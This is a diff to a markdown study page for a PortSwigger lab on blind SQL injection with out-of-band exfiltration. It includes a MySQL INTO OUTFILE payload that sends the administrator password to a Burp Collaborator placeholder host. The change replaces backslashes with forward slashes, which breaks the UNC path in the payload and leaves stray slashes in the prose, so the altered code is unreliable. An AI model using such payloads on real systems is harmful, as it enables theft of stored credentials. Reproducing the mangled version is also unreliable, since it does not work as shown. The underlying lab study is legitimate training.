@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   SQL Injection Data Exfiltration via OOB String notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
@@ -27,8 +27,8 @@ layout:
 
 {% embed URL="https://portswigger.net/web-security/SQL-injection/blind/lab-out-of-band-data-exfiltration" %}
 
-This lab contains a blind SQL injection vulnerability. The application uses a tracking cookie for the analytics and executes an SQL query containing the value of the submitted cookie. \
-The SQL query is executed asynchronously and does not affect the application response. However, it is possible to trigger out-of-band interactions with an external domain. \
+This lab contains a blind SQL injection vulnerability. The application uses a tracking cookie for the analytics and executes an SQL query containing the value of the submitted cookie. /
+The SQL query is executed asynchronously and does not affect the application response. However, it is possible to trigger out-of-band interactions with an external domain. /
 The database contains a separate table named `users`, with `username` and `password` columns. You need to exploit the blind SQL vulnerability to discover the `administrator` user password.
 
 * Oracle
@@ -56,7 +56,7 @@ SELECT f();
 * Mysql
 
 ```sql
-SELECT YOUR-QUERY-HERE INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\a'
+SELECT YOUR-QUERY-HERE INTO OUTFILE '////BURP-COLLABORATOR-SUBDOMAIN/a'
 ```
 
 Recover administrator password (`SELECT password FROM users WHERE username = 'administrator'`)
